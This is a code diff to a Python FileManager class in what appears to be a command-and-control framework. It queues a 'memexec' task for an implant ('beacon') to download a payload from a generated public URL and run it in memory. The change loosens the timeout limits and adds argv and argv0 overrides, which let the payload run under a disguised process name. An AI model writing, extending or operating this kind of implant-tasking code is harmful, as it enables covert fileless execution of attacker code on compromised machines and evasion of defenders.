@@ -769,9 +769,12 @@ class FileManager:
                 )
                 compression = "zlib"
         try:
-            timeout = max(0.5, min(float(args.get("timeout", 60)), 3600.0))
+            timeout_value = float(args.get("timeout", 60))
         except (TypeError, ValueError) as exc:
             raise ValueError("timeout must be a number") from exc
+        if timeout_value < 0:
+            raise ValueError("timeout must be >= 0")
+        timeout = None if timeout_value == 0 else max(0.5, min(timeout_value, 86400.0))
         delivery_size = int(delivery_artifact.get("size", 0) or 0)
         original_size = int(artifact.get("size", 0) or 0)
         ticket = self.store.create_ticket(
@@ -787,21 +790,23 @@ class FileManager:
         concrete_path = f"/d/{ticket['token']}/{quote(str(delivery_artifact.get('storage_folder') or ''), safe='')}/{quote(str(delivery_artifact.get('storage_filename') or ''), safe='')}"
         concrete_url = self._public_url(concrete_path)
         ticket["download_url"] = concrete_url
+        memexec_args = {
+            "url": concrete_url,
+            "mode": "url",
+            "compression": compression,
+            "max_bytes": max(original_size, delivery_size, 1),
+            "timeout": timeout,
+            "expected_sha256": str(delivery_artifact.get("sha256") or ""),
+        }
+        raw_argv = args.get("argv") if args.get("argv") is not None else args.get("exec_args")
+        if raw_argv not in (None, ""):
+            memexec_args["argv"] = raw_argv
+        if str(args.get("argv0") or "").strip():
+            memexec_args["argv0"] = str(args.get("argv0")).strip()
         task = self.runtime.tasks.create_task(
             beacon_id,
             plugin="memexec",
-            args={
-                "url": concrete_url,
-                "mode": "url",
-                "compression": compression,
-                "max_bytes": max(original_size, delivery_size, 1),
-                "timeout": timeout,
-                "ticket_id": ticket["ticket_id"],
-                "source_artifact_id": artifact_id,
-                "delivery_artifact_id": delivery_artifact.get("artifact_id"),
-                "expected_sha256": str(delivery_artifact.get("sha256") or ""),
-                "compressed": bool(compression),
-            },
+            args=memexec_args,
             risk="R3",
             display=f"内存执行 {artifact.get('name', 'program')}",
         )
